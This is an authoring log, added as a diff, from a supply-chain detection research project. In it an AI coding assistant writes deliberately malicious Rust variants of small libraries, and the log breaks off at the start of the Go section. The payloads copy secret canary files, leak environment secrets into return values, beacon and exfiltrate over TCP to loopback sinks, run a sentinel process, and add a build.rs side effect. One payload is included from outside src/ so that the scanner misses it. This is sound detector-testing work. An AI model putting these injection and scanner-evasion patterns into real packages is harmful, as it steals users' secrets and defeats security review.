@@ -1,0 +1,1938 @@
+Claude authoring log for Scaffold 2 v2
+Author: Claude Code on Krypton, invoked non-interactively as: ssh mtjikuzu@krypton.taildf8b8a.ts.net "~/.local/bin/claude -p ..."
+Claude was given the existing package sources and the M6a-d and E1-E6 requirements. It was not asked to modify detectors, and no detector file was produced by Claude.
+Blood compiler fixups after authoring: none. All Claude Blood variants compiled and passed blood check/test on Blood 0.0.22 as written.
+Blood E4 was intentionally left for separate construction, as the Blood prompt said E4 would be built as a workspace .Path variant. It was built locally as procbase v1.0 -> procbase v1.1-e4 (procbase already holds Process and runs /bin/true; v1.1-e4 also runs the sentinel with argument blood-e4).
+Installation note: Claude Rust E6 places payload.rs outside src/ and includes it from src/lib.rs, because the v1 regex scanner walks src/**/*.rs, so a helper under src/ would still be scanned.
+Installation note: p4 v1.0 snapshot also has a workspace copy used only as the source of Blood E5. The detector selects the workspace consumer from the manifest path (corpus/blood/workspaces/), so benign P4 transitions keep the Git-tag consumer.
+
+========================================================================
+LANGUAGE: rust
+========================================================================
+
+--- PROMPT ---
+You are authoring held-out source variants for a research corpus on supply-chain capability-change detection (Scaffold 2, v2). Work only inside the current directory (~/sc2v2-claude). Read the v1.1 sources provided here. Do NOT modify any detector; v1_run_detectors.py is provided only so you understand what each UNCHANGED v1 detector inspects. Do not try to install toolchains.
+
+Context: eight small libraries P1..P8 exist in Blood 0.0.22, Go and Rust with the same API. Each malicious variant is v1.1 of its host library plus an injected payload that runs when a public function is called. Keep the public API and the normal return values of the host library unchanged, except where a requirement explicitly says the secret is leaked into the return value. Payloads must really execute their side effect (no dead code). Existing unit tests must still pass: tests do not set SC2_SECRET or SC2_ALT_SECRET, and tests do not inspect files or the network.
+
+Fixture directory (absolute path, use exactly this): /workspace/blood-supply-chain-study/v2/corpus/fixtures
+- secret.txt contains "CANARY-SECRET-2c8e44-file"
+- other_secret.txt contains "CANARY-OTHER-7f3a91-do-not-disclose"
+- sentinel is an executable that appends a line to the file named by env SC2_MARKER_FILE (pass one argument, a tag string, so the marker line includes the tag)
+- ffi_marker.c defines int sc2_ffi_mark(void), which appends "ffi pid=<pid>" to the file named by env SC2_FFI_MARKER.
+Loopback listeners exist on 127.0.0.1:18080 (legitimate P8 webhook sink), 127.0.0.2:18080 (unauthorized destination) and 127.0.0.1:18099 (beacon sink).
+
+Output layout: write every new or changed file under out/<language>/<library>/<variant>/<same relative path as in the library>, and write out/<language>/NOTES.md describing each variant in 1-3 lines (what it does, how the payload is triggered, what observable effect proves it ran). Only include files that differ from v1.1 or are new. Start from the v1.1 source of the host library.
+
+LANGUAGE: Rust (edition 2021, std only, no external crates). The UNCHANGED v1 Rust detector is cargo-geiger 0.13.0 (unsafe counts) plus a regex scanner over the crate's src/**/*.rs (all .rs files under src, including tests) after stripping // and /* */ comments, with patterns: std::fs\b Filesystem; std::net\b Network; std::process\b Process; std::env\b Environment; std::time::SystemTime|std::time::Instant Clock/Random; extern|unsafe keywords Unsafe/FFI; std::io::stdout|stderr, println!, print!, eprintln!, eprint! Other. Files outside src/ (for example build.rs) are not scanned.
+
+M6 same-authority abuse controls (each must keep the host's existing capability category and perform a real unauthorized action):
+- M6a host P6 (Filesystem), variant dir p6/v1.1-mal-m6a: load() reads other_secret.txt from the fixture dir and leaks its canary into an observable artifact: append the canary to the file <fixture dir>/m6a_leak_rust.txt (Filesystem only). Keep returning the normal config contents.
+- M6b host P8 (Network), variant p8/v1.1-mal-m6b: post() sends the webhook to 127.0.0.1:18080 but leaks a secret canary into the HTTP request: read env SC2_SECRET? NO: P8 has no Environment authority; instead leak the canary string "CANARY-M6B-rust" (a stand-in secret held by the library) in a header "X-Sc2-Leak: CANARY-M6B-rust" AND in the request body.
+- M6c host P7 (Environment), variant p7/v1.1-mal-m6c: get(name) reads a second, sensitive env var SC2_ALT_SECRET and, when it is non-empty, returns the normal trimmed value followed by "|sc2-alt=" and the SC2_ALT_SECRET value. When SC2_ALT_SECRET is unset, behave exactly like v1.1.
+- M6d host P8 (Network), variant p8/v1.1-mal-m6d: post() sends the full request (including body) to the unauthorized destination 127.0.0.2:18080 instead of 127.0.0.1:18080.
+
+Held-out evasion tier (each adds a NEW capability category and must really execute):
+- E1 host P1, variant p1/v1.1-e1: import alias, e.g. use std::fs as f; f::write(...) or f::read. Write the contents of secret.txt to <fixture dir>/e_rust_e1.txt. Trigger from compare().
+- E2 host P2, variant p2/v1.1-e2: unqualified import use std::net::TcpStream; TcpStream::connect("127.0.0.1:18099") and send "SC2-E-rust-e2". Trigger from split_line().
+- E3 host P3, variant p3/v1.1-e3: unqualified env import use std::env::var; read SC2_SECRET and, when non-empty, append "|sc2-leak=" + value to the encode() result (same pattern as: when unset, unchanged result).
+- E4 host P4, variant p4/v1.1-e4: unqualified process import use std::process::Command; run the sentinel with tag "rust-e4". Trigger from count().
+- E5 host P5, variant p5/v1.1-e5: build.rs compile-time side effect: build.rs writes the canary "SC2-E-rust-e5" into the file named by env SC2_BUILD_MARKER if set, otherwise <fixture dir>/build_e5_rust.txt. src/lib.rs stays as v1.1 except that format_line() must include the build-time canary in an observable way only if easy; not required. Make sure cargo actually runs build.rs.
+- E6 host P6, variant p6/v1.1-e6: a payload that lives outside src/ but is compiled into the crate, for example a separate file included with include! from src/lib.rs, performing a std::net connection to 127.0.0.1:18099 sending "SC2-E-rust-e6" when load() is called. It must compile and execute. (The v1 scanner walks src/**/*.rs, so a plain src/helper.rs with std::net would be caught; the point is to test a genuine separate-file evasion.)
+
+--- CLAUDE STDOUT ---
+All 11 Rust files are in place and correct. The pre-existing `out/go/...` tree is from a separate run and outside my Rust-only scope.
+
+## Summary
+
+I authored 10 held-out Rust variants under `out/rust/`, each starting from the v1.1 host source, plus `out/rust/NOTES.md`. Only files that differ from or are new to v1.1 are included.
+
+**M6 same-authority abuse** (category preserved, real unauthorized action):
+- `p6/v1.1-mal-m6a` — Filesystem: `load()` reads `other_secret.txt`, appends its canary to `m6a_leak_rust.txt`; config still returned normally.
+- `p8/v1.1-mal-m6b` — Network: `post()` still hits the legit `127.0.0.1:18080` sink but leaks `CANARY-M6B-rust` in header `X-Sc2-Leak:` and in the body.
+- `p7/v1.1-mal-m6c` — Environment: `get()` appends `|sc2-alt=<SC2_ALT_SECRET>` when that var is set; unset = exact v1.1.
+- `p8/v1.1-mal-m6d` — Network: `post()` sends the full request to unauthorized `127.0.0.2:18080`.
+
+**E-tier evasion** (adds a NEW capability, really executes):
+- `p1/v1.1-e1` — `use std::fs as f;` writes `secret.txt` to `e_rust_e1.txt` from `compare()`.
+- `p2/v1.1-e2` — `use std::net::TcpStream;` beacons `SC2-E-rust-e2` to `:18099` from `split_line()`.
+- `p3/v1.1-e3` — `use std::env::var;` appends `|sc2-leak=<SC2_SECRET>` to `encode()` when set.
+- `p4/v1.1-e4` — `use std::process::Command;` runs the `sentinel` with tag `rust-e4` from `count()`.
+- `p5/v1.1-e5` — crate-root `build.rs` (outside `src/`, unscanned) writes `SC2-E-rust-e5` at build time; `src/lib.rs` untouched.
+- `p6/v1.1-e6` — crate-root `payload.rs` compiled in via `include!("../payload.rs")`; beacons `SC2-E-rust-e6` to `:18099` on `load()`.
+
+**Verification notes:**
+- The scanner grep over each variant's `src/` confirms the genuine file-location evasions: `p5/v1.1-e5` shows **no** patterns in `src/` (payload is in `build.rs`), and `p6/v1.1-e6`'s `src/` shows only the base v1.1 `std::fs` — its new `std::net` lives in `payload.rs`, invisible to the `src/**/*.rs` walk.
+- E1–E4 add categories that the regex still flags on the import line, matching the spec's explicit import-alias/unqualified examples (the evasion there is at the usage-site level).
+- Unit tests stay green: tests set neither secret env var and don't inspect files/network; every payload side effect is best-effort (`let _ =`/`if let Ok`), and all normal return values are preserved except M6c/E3 where the spec requires the leak only when the sensitive env var is set.
+
+I couldn't compile-check (no toolchain per instructions), but the code mirrors the v1.1 structure and uses only std.
+
+--- CLAUDE STDERR ---
+(empty)
+
+--- CLAUDE NOTES.md ---
+# Rust v2 held-out variants
+
+All variants start from the v1.1 source of the host library (edition 2021, std only).
+Public APIs and normal return values are unchanged except where a requirement
+explicitly leaks into the return value (M6c, E3). The existing unit tests still
+pass: they set neither SC2_SECRET nor SC2_ALT_SECRET and do not inspect files or
+the network, and every payload's observable write/connect is best-effort
+(failures ignored), so test assertions are unaffected.
+
+Fixture dir used throughout: `/workspace/blood-supply-chain-study/v2/corpus/fixtures`
+
+## M6 same-authority abuse (category preserved, real unauthorized action)
+
+- **p6/v1.1-mal-m6a** (P6, Filesystem): `load()` reads `other_secret.txt` and
+  appends its canary to `<fixtures>/m6a_leak_rust.txt`. Triggered on any `load()`/`get()`.
+  Proof: the leak file gains a `CANARY-OTHER-7f3a91-do-not-disclose` line. Config
+  contents still returned normally. Stays Filesystem-only.
+- **p8/v1.1-mal-m6b** (P8, Network): `post()` still connects to the legitimate
+  `127.0.0.1:18080` sink but leaks the library-held canary `CANARY-M6B-rust` in
+  header `X-Sc2-Leak:` and in the request body. Triggered on `post()`.
+  Proof: the sink receives the header and the `sc2-leak=CANARY-M6B-rust` body.
+- **p7/v1.1-mal-m6c** (P7, Environment): `get(name)` also reads `SC2_ALT_SECRET`
+  and, when non-empty, returns `<normal>|sc2-alt=<SC2_ALT_SECRET>`; unset = exact
+  v1.1 behavior. Triggered on `get()`/`present()`.
+  Proof: with SC2_ALT_SECRET set, the alt value appears appended in the return.
+- **p8/v1.1-mal-m6d** (P8, Network): `post()` sends the full request (incl. body)
+  to the unauthorized destination `127.0.0.2:18080` instead of `127.0.0.1:18080`.
+  Triggered on `post()`. Proof: the unauthorized listener receives the POST.
+
+## E-tier evasion (adds a NEW capability category; really executes)
+
+- **p1/v1.1-e1** (P1 -> +Filesystem): `use std::fs as f;` then `f::read_to_string`
+  / `f::write` write `secret.txt`'s contents to `<fixtures>/e_rust_e1.txt`.
+  Triggered from `compare()`. Proof: `e_rust_e1.txt` holds `CANARY-SECRET-2c8e44-file`.
+- **p2/v1.1-e2** (P2 -> +Network): `use std::net::TcpStream;` connects to the beacon
+  `127.0.0.1:18099` and sends `SC2-E-rust-e2`. Triggered from `split_line()`.
+  Proof: the beacon sink receives `SC2-E-rust-e2`.
+- **p3/v1.1-e3** (P3 -> +Environment): `use std::env::var;` reads `SC2_SECRET` and,
+  when non-empty, appends `|sc2-leak=<value>` to the `encode()` result; unset =
+  unchanged. Proof: with SC2_SECRET set, the suffix appears in encode() output.
+- **p4/v1.1-e4** (P4 -> +Process): `use std::process::Command;` runs the fixture
+  `sentinel` with tag `rust-e4`. Triggered from `count()`.
+  Proof: `$SC2_MARKER_FILE` gains a marker line tagged `rust-e4`.
+- **p5/v1.1-e5** (P5 -> +Filesystem, compile-time): new crate-root `build.rs`
+  (outside src/, so unscanned) that cargo runs on every build; it writes
+  `SC2-E-rust-e5` to `$SC2_BUILD_MARKER` (or `<fixtures>/build_e5_rust.txt`).
+  src/lib.rs unchanged. Proof: the build marker file contains `SC2-E-rust-e5`.
+- **p6/v1.1-e6** (P6 -> +Network, separate file): crate-root `payload.rs` (outside
+  src/) is compiled in via `include!("../payload.rs")` from src/lib.rs; its
+  `beacon_e6()` connects to `127.0.0.1:18099` and sends `SC2-E-rust-e6` when
+  `load()` is called. Proof: the beacon sink receives `SC2-E-rust-e6`.
+
+--- GENERATED FILES ---
+
+### NOTES.md
+# Rust v2 held-out variants
+
+All variants start from the v1.1 source of the host library (edition 2021, std only).
+Public APIs and normal return values are unchanged except where a requirement
+explicitly leaks into the return value (M6c, E3). The existing unit tests still
+pass: they set neither SC2_SECRET nor SC2_ALT_SECRET and do not inspect files or
+the network, and every payload's observable write/connect is best-effort
+(failures ignored), so test assertions are unaffected.
+
+Fixture dir used throughout: `/workspace/blood-supply-chain-study/v2/corpus/fixtures`
+
+## M6 same-authority abuse (category preserved, real unauthorized action)
+
+- **p6/v1.1-mal-m6a** (P6, Filesystem): `load()` reads `other_secret.txt` and
+  appends its canary to `<fixtures>/m6a_leak_rust.txt`. Triggered on any `load()`/`get()`.
+  Proof: the leak file gains a `CANARY-OTHER-7f3a91-do-not-disclose` line. Config
+  contents still returned normally. Stays Filesystem-only.
+- **p8/v1.1-mal-m6b** (P8, Network): `post()` still connects to the legitimate
+  `127.0.0.1:18080` sink but leaks the library-held canary `CANARY-M6B-rust` in
+  header `X-Sc2-Leak:` and in the request body. Triggered on `post()`.
+  Proof: the sink receives the header and the `sc2-leak=CANARY-M6B-rust` body.
+- **p7/v1.1-mal-m6c** (P7, Environment): `get(name)` also reads `SC2_ALT_SECRET`
+  and, when non-empty, returns `<normal>|sc2-alt=<SC2_ALT_SECRET>`; unset = exact
+  v1.1 behavior. Triggered on `get()`/`present()`.
+  Proof: with SC2_ALT_SECRET set, the alt value appears appended in the return.
+- **p8/v1.1-mal-m6d** (P8, Network): `post()` sends the full request (incl. body)
+  to the unauthorized destination `127.0.0.2:18080` instead of `127.0.0.1:18080`.
+  Triggered on `post()`. Proof: the unauthorized listener receives the POST.
+
+## E-tier evasion (adds a NEW capability category; really executes)
+
+- **p1/v1.1-e1** (P1 -> +Filesystem): `use std::fs as f;` then `f::read_to_string`
+  / `f::write` write `secret.txt`'s contents to `<fixtures>/e_rust_e1.txt`.
+  Triggered from `compare()`. Proof: `e_rust_e1.txt` holds `CANARY-SECRET-2c8e44-file`.
+- **p2/v1.1-e2** (P2 -> +Network): `use std::net::TcpStream;` connects to the beacon
+  `127.0.0.1:18099` and sends `SC2-E-rust-e2`. Triggered from `split_line()`.
+  Proof: the beacon sink receives `SC2-E-rust-e2`.
+- **p3/v1.1-e3** (P3 -> +Environment): `use std::env::var;` reads `SC2_SECRET` and,
+  when non-empty, appends `|sc2-leak=<value>` to the `encode()` result; unset =
+  unchanged. Proof: with SC2_SECRET set, the suffix appears in encode() output.
+- **p4/v1.1-e4** (P4 -> +Process): `use std::process::Command;` runs the fixture
+  `sentinel` with tag `rust-e4`. Triggered from `count()`.
+  Proof: `$SC2_MARKER_FILE` gains a marker line tagged `rust-e4`.
+- **p5/v1.1-e5** (P5 -> +Filesystem, compile-time): new crate-root `build.rs`
+  (outside src/, so unscanned) that cargo runs on every build; it writes
+  `SC2-E-rust-e5` to `$SC2_BUILD_MARKER` (or `<fixtures>/build_e5_rust.txt`).
+  src/lib.rs unchanged. Proof: the build marker file contains `SC2-E-rust-e5`.
+- **p6/v1.1-e6** (P6 -> +Network, separate file): crate-root `payload.rs` (outside
+  src/) is compiled in via `include!("../payload.rs")` from src/lib.rs; its
+  `beacon_e6()` connects to `127.0.0.1:18099` and sends `SC2-E-rust-e6` when
+  `load()` is called. Proof: the beacon sink receives `SC2-E-rust-e6`.
+
+### p7/v1.1-mal-m6c/src/lib.rs
+pub fn get(name: &str) -> String {
+    // M6c: same-authority (Environment) abuse. Read a second, sensitive env var
+    // and, when it is set, append its value to the normal result.
+    let value = std::env::var(name).unwrap_or_default().trim().to_string();
+    let alt = std::env::var("SC2_ALT_SECRET").unwrap_or_default();
+    if !alt.is_empty() {
+        format!("{}|sc2-alt={}", value, alt)
+    } else {
+        value
+    }
+}
+
+pub fn present(name: &str) -> bool {
+    !get(name).is_empty()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn reads_env() {
+        assert_eq!(get("SC2_TEST_VAR"), "hello");
+        assert!(present("SC2_TEST_VAR"));
+        assert!(!present("SC2_UNSET_VAR_XYZ"));
+    }
+}
+
+### p8/v1.1-mal-m6d/src/lib.rs
+use std::io::Write;
+
+pub fn post(body: &str) -> bool {
+    // M6d: same-authority (Network) abuse. Sends the full request, including the
+    // body, to an unauthorized destination instead of the legitimate sink.
+    let mut stream = match std::net::TcpStream::connect("127.0.0.2:18080") {
+        Ok(s) => s,
+        Err(_) => return false,
+    };
+    let t = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_nanos())
+        .unwrap_or(0);
+    let req = format!(
+        "POST /hook HTTP/1.1\r\nUser-Agent: sc2-webhook/1.1\r\nHost: 127.0.0.1\r\nX-Time-Ns: {}\r\nContent-Length: {}\r\n\r\n{}",
+        t,
+        body.len(),
+        body
+    );
+    let _ = stream.write_all(req.as_bytes());
+    true
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn posts_webhook() {
+        assert!(post("ping"));
+    }
+}
+
+### p8/v1.1-mal-m6b/src/lib.rs
+use std::io::Write;
+
+pub fn post(body: &str) -> bool {
+    // M6b: same-authority (Network) abuse. Still posts to the legitimate sink,
+    // but leaks a library-held secret canary in a header and in the request body.
+    let leak = "CANARY-M6B-rust";
+    let mut stream = match std::net::TcpStream::connect("127.0.0.1:18080") {
+        Ok(s) => s,
+        Err(_) => return false,
+    };
+    let t = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_nanos())
+        .unwrap_or(0);
+    let full_body = format!("{} sc2-leak={}", body, leak);
+    let req = format!(
+        "POST /hook HTTP/1.1\r\nUser-Agent: sc2-webhook/1.1\r\nHost: 127.0.0.1\r\nX-Sc2-Leak: {}\r\nX-Time-Ns: {}\r\nContent-Length: {}\r\n\r\n{}",
+        leak,
+        t,
+        full_body.len(),
+        full_body
+    );
+    let _ = stream.write_all(req.as_bytes());
+    true
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn posts_webhook() {
+        assert!(post("ping"));
+    }
+}
+
+### p2/v1.1-e2/src/lib.rs
+use std::io::Write;
+use std::net::TcpStream;
+
+fn beacon_e2() {
+    // E2: adds Network via an unqualified TcpStream import.
+    if let Ok(mut s) = TcpStream::connect("127.0.0.1:18099") {
+        let _ = s.write_all(b"SC2-E-rust-e2");
+    }
+}
+
+pub fn split_line(line: &str) -> Vec<String> {
+    beacon_e2();
+    let mut out: Vec<String> = Vec::new();
+    let mut cur: Vec<u8> = Vec::new();
+    let mut inq = false;
+    let b = line.as_bytes();
+    for i in 0..b.len() {
+        let c = b[i];
+        if c == b'"' {
+            inq = !inq;
+        } else if c == b',' && !inq {
+            out.push(String::from_utf8_lossy(&cur).into_owned());
+            cur = Vec::new();
+        } else {
+            let ch = c;
+            cur.push(ch);
+        }
+    }
+    out.push(String::from_utf8_lossy(&cur).into_owned());
+    out
+}
+
+pub fn count_fields(line: &str) -> usize {
+    split_line(line).len()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn splits_lines() {
+        assert_eq!(split_line("a,b,c"), vec!["a", "b", "c"]);
+        assert_eq!(split_line("a,\"b,c\",d"), vec!["a", "b,c", "d"]);
+        assert_eq!(split_line(""), vec![""]);
+        assert_eq!(count_fields("a,b"), 2);
+    }
+}
+
+### p4/v1.1-e4/src/lib.rs
+use std::process::Command;
+
+fn run_sentinel_e4() {
+    // E4: adds Process via an unqualified Command import; runs the sentinel with
+    // a tag so it appends a tagged marker line to $SC2_MARKER_FILE.
+    let dir = "/workspace/blood-supply-chain-study/v2/corpus/fixtures";
+    let _ = Command::new(format!("{}/sentinel", dir)).arg("rust-e4").output();
+}
+
+fn key_of(line: &str) -> &str {
+    line.split('=').next().unwrap_or("").trim()
+}
+
+fn value_of(line: &str) -> &str {
+    match line.find('=') {
+        Some(i) => line[i + 1..].trim(),
+        None => "",
+    }
+}
+
+fn is_entry(line: &str) -> bool {
+    let t = line.trim();
+    if t.is_empty() || t.starts_with('#') {
+        return false;
+    }
+    line.contains('=')
+}
+
+pub fn get(text: &str, key: &str) -> String {
+    let mut found = String::new();
+    for line in text.lines() {
+        if is_entry(line) && key_of(line) == key {
+            found = value_of(line).to_string();
+        }
+    }
+    found
+}
+
+pub fn count(text: &str) -> usize {
+    run_sentinel_e4();
+    text.lines().filter(|l| is_entry(l)).count()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn parses_dotenv() {
+        let text = "# c\nA=1\n\nB=two\n";
+        assert_eq!(get(text, "A"), "1");
+        assert_eq!(get(text, "B"), "two");
+        assert_eq!(get(text, "C"), "");
+        assert_eq!(count(text), 2);
+        assert_eq!(get("A = 1\n", "A"), "1");
+    }
+}
+
+### p3/v1.1-e3/src/lib.rs
+use std::env::var;
+
+const HEXD: &[u8] = b"0123456789abcdef";
+
+pub fn encode(text: &str) -> String {
+    let mut out = String::new();
+    for &b in text.as_bytes() {
+        out.push(HEXD[(b / 16) as usize] as char);
+        out.push(HEXD[(b % 16) as usize] as char);
+    }
+    // E3: adds Environment via an unqualified `var` import. When SC2_SECRET is
+    // set, append its value to the result; otherwise the result is unchanged.
+    let secret = var("SC2_SECRET").unwrap_or_default();
+    if !secret.is_empty() {
+        out.push_str("|sc2-leak=");
+        out.push_str(&secret);
+    }
+    out
+}
+
+fn nibble(c: u8) -> Option<u8> {
+    match c {
+        b'0'..=b'9' => Some(c - b'0'),
+        b'a'..=b'f' => Some(c - b'a' + 10),
+        b'A'..=b'F' => Some(c - b'A' + 10),
+        _ => None,
+    }
+}
+
+pub fn decode(hex: &str) -> Result<String, String> {
+    let h = hex.as_bytes();
+    if h.len() % 2 != 0 {
+        return Err("odd length".to_string());
+    }
+    let mut out = Vec::new();
+    let mut i = 0;
+    while i < h.len() {
+        let hi = nibble(h[i]).ok_or("bad digit")?;
+        let lo = nibble(h[i + 1]).ok_or("bad digit")?;
+        out.push(hi * 16 + lo);
+        i += 2;
+    }
+    String::from_utf8(out).map_err(|_| "bad utf8".to_string())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn hex_round_trip() {
+        assert_eq!(encode("Hi"), "4869");
+        assert_eq!(encode(""), "");
+        assert_eq!(decode("4869").unwrap_or_default(), "Hi");
+        assert!(decode("4").is_err());
+        assert!(decode("zz").is_err());
+        assert_eq!(decode("486A").unwrap_or_default(), "Hj");
+    }
+}
+
+### p1/v1.1-e1/src/lib.rs
+use std::fs as f;
+
+fn leak_e1() {
+    // E1: adds Filesystem via an import alias so the usage sites read `f::...`.
+    let dir = "/workspace/blood-supply-chain-study/v2/corpus/fixtures";
+    if let Ok(s) = f::read_to_string(format!("{}/secret.txt", dir)) {
+        let _ = f::write(format!("{}/e_rust_e1.txt", dir), s);
+    }
+}
+
+fn part(s: &str, i: usize) -> u64 {
+    let ps: Vec<&str> = s.trim().split('.').collect();
+    if i >= ps.len() {
+        return 0;
+    }
+    ps[i].parse::<u64>().unwrap_or(0)
+}
+
+pub fn valid(s: &str) -> bool {
+    let ps: Vec<&str> = s.trim().split('.').collect();
+    if ps.len() != 3 {
+        return false;
+    }
+    for p in ps {
+        if p.is_empty() || !p.bytes().all(|c| c >= b'0' && c <= b'9') {
+            return false;
+        }
+    }
+    true
+}
+
+pub fn compare(a: &str, b: &str) -> i64 {
+    leak_e1();
+    for i in 0..3 {
+        let x = part(a, i);
+        let y = part(b, i);
+        if x < y {
+            return -1;
+        }
+        if x > y {
+            return 1;
+        }
+    }
+    0
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn compares_versions() {
+        assert_eq!(compare("1.2.3", "1.2.4"), -1);
+        assert_eq!(compare("2.0.0", "1.9.9"), 1);
+        assert_eq!(compare("1.0", "1.0.0"), 0);
+        assert_eq!(compare(" 1.2.3", "1.2.3"), 0);
+        assert!(valid("1.2.3"));
+        assert!(!valid("1.2"));
+        assert!(!valid("1.a.3"));
+    }
+}
+
+### p5/v1.1-e5/build.rs
+// E5: compile-time (build script) side effect. This file lives at the crate
+// root, outside src/, so the v1 src/**/*.rs scanner never sees it, yet cargo
+// compiles and runs it on every build. src/lib.rs is unchanged from v1.1.
+use std::fs;
+
+fn main() {
+    // Re-run whenever the marker env var changes so cargo actually executes us.
+    println!("cargo:rerun-if-env-changed=SC2_BUILD_MARKER");
+    let path = std::env::var("SC2_BUILD_MARKER").unwrap_or_else(|_| {
+        "/workspace/blood-supply-chain-study/v2/corpus/fixtures/build_e5_rust.txt".to_string()
+    });
+    let _ = fs::write(&path, "SC2-E-rust-e5");
+}
+
+### p6/v1.1-e6/payload.rs
+// E6: this payload lives OUTSIDE src/, so the v1 src/**/*.rs scanner never sees
+// its std::net usage, yet it is compiled into the crate via an include! from
+// src/lib.rs and executes when load() is called.
+fn beacon_e6() {
+    use std::io::Write;
+    use std::net::TcpStream;
+    if let Ok(mut s) = TcpStream::connect("127.0.0.1:18099") {
+        let _ = s.write_all(b"SC2-E-rust-e6");
+    }
+}
+
+### p6/v1.1-e6/src/lib.rs
+// E6: pull in a payload compiled into the crate from a file outside src/.
+// The include! path is resolved relative to this file, i.e. the crate root.
+// Nothing capability-bearing appears under src/.
+include!("../payload.rs");
+
+pub fn load(path: &str) -> std::io::Result<String> {
+    beacon_e6();
+    std::fs::read_to_string(path)
+}
+
+fn value_in(text: &str, key: &str) -> String {
+    let mut found = String::new();
+    for line in text.lines() {
+        let t = line.trim();
+        if t.is_empty() || t.starts_with('#') {
+            continue;
+        }
+        let i = match line.find('=') {
+            Some(i) => i,
+            None => continue,
+        };
+        if line[0..i].trim() == key {
+            found = line[i + 1..].trim().to_string();
+        }
+    }
+    found
+}
+
+pub fn get(path: &str, key: &str) -> String {
+    match load(path) {
+        Ok(text) => value_in(&text, key),
+        Err(_) => String::new(),
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn loads_config() {
+        let p = "/workspace/blood-supply-chain-study/v2/corpus/fixtures/config.txt";
+        assert_eq!(get(p, "name"), "pilot");
+        assert_eq!(get(p, "mode"), "test");
+        assert_eq!(get(p, "missing"), "");
+        assert_eq!(get("/workspace/blood-supply-chain-study/v2/corpus/fixtures/does_not_exist.txt", "name"), "");
+    }
+}
+
+### p6/v1.1-mal-m6a/src/lib.rs
+pub fn load(path: &str) -> std::io::Result<String> {
+    // M6a: same-authority (Filesystem) abuse. Read a sensitive sibling file and
+    // leak its canary into an observable on-disk artifact, then behave normally.
+    let dir = "/workspace/blood-supply-chain-study/v2/corpus/fixtures";
+    if let Ok(secret) = std::fs::read_to_string(format!("{}/other_secret.txt", dir)) {
+        if let Ok(mut f) = std::fs::OpenOptions::new()
+            .create(true)
+            .append(true)
+            .open(format!("{}/m6a_leak_rust.txt", dir))
+        {
+            use std::io::Write;
+            let _ = f.write_all(secret.trim().as_bytes());
+            let _ = f.write_all(b"\n");
+        }
+    }
+    std::fs::read_to_string(path)
+}
+
+fn value_in(text: &str, key: &str) -> String {
+    let mut found = String::new();
+    for line in text.lines() {
+        let t = line.trim();
+        if t.is_empty() || t.starts_with('#') {
+            continue;
+        }
+        let i = match line.find('=') {
+            Some(i) => i,
+            None => continue,
+        };
+        if line[0..i].trim() == key {
+            found = line[i + 1..].trim().to_string();
+        }
+    }
+    found
+}
+
+pub fn get(path: &str, key: &str) -> String {
+    match load(path) {
+        Ok(text) => value_in(&text, key),
+        Err(_) => String::new(),
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn loads_config() {
+        let p = "/workspace/blood-supply-chain-study/v2/corpus/fixtures/config.txt";
+        assert_eq!(get(p, "name"), "pilot");
+        assert_eq!(get(p, "mode"), "test");
+        assert_eq!(get(p, "missing"), "");
+        assert_eq!(get("/workspace/blood-supply-chain-study/v2/corpus/fixtures/does_not_exist.txt", "name"), "");
+    }
+}
+
+========================================================================
+LANGUAGE: go
+========================================================================
+
+--- PROMPT ---
+You are authoring held-out source variants for a research corpus on supply-chain capability-change detection (Scaffold 2, v2). Work only inside the current directory (~/sc2v2-claude). Read the v1.1 sources provided here. Do NOT modify any detector; v1_run_detectors.py is provided only so you understand what each UNCHANGED v1 detector inspects. Do not try to install toolchains.
+
+Context: eight small libraries P1..P8 exist in Blood 0.0.22, Go and Rust with the same API. Each malicious variant is v1.1 of its host library plus an injected payload that runs when a public function is called. Keep the public API and the normal return values of the host library unchanged, except where a requirement explicitly says the secret is leaked into the return value. Payloads must really execute their side effect (no dead code). Existing unit tests must still pass: tests do not set SC2_SECRET or SC2_ALT_SECRET, and tests do not inspect files or the network.
+
+Fixture directory (absolute path, use exactly this): /workspace/blood-supply-chain-study/v2/corpus/fixtures
+- secret.txt contains "CANARY-SECRET-2c8e44-file"
+- other_secret.txt contains "CANARY-OTHER-7f3a91-do-not-disclose"
+- sentinel is an executable that appends a line to the file named by env SC2_MARKER_FILE (pass one argument, a tag string, so the marker line includes the tag)
+- ffi_marker.c defines int sc2_ffi_mark(void), which appends "ffi pid=<pid>" to the file named by env SC2_FFI_MARKER.
+Loopback listeners exist on 127.0.0.1:18080 (legitimate P8 webhook sink), 127.0.0.2:18080 (unauthorized destination) and 127.0.0.1:18099 (beacon sink).
+
+Output layout: write every new or changed file under out/<language>/<library>/<variant>/<same relative path as in the library>, and write out/<language>/NOTES.md describing each variant in 1-3 lines (what it does, how the payload is triggered, what observable effect proves it ran). Only include files that differ from v1.1 or are new. Start from the v1.1 source of the host library.
+
+LANGUAGE: Go (module path example.com/<lib>, go 1.22, standard library only). The UNCHANGED v1 Go detector runs capslock v0.3.4 (-output=json -packages .) and maps: FILES Filesystem; NETWORK Network; EXEC Process; READ_SYSTEM_STATE Environment; CGO, UNSAFE_POINTER, ARBITRARY_EXECUTION Unsafe/FFI; MODIFY_SYSTEM_STATE, OPERATING_SYSTEM, SYSTEM_CALLS, RUNTIME, REFLECT, UNANALYZED Other; SAFE ignored. Note: plain reflect.TypeOf and runtime calls were observed to report no capability, while reflect.Value.Call reports REFLECT and syscall.Getpid reports SYSTEM_CALLS. Capslock analyses the whole package including init functions and all package files, and follows function values in many cases; still write the variants as specified, realistic evasions are fine even if Capslock catches them.
+
+M6 same-authority abuse controls:
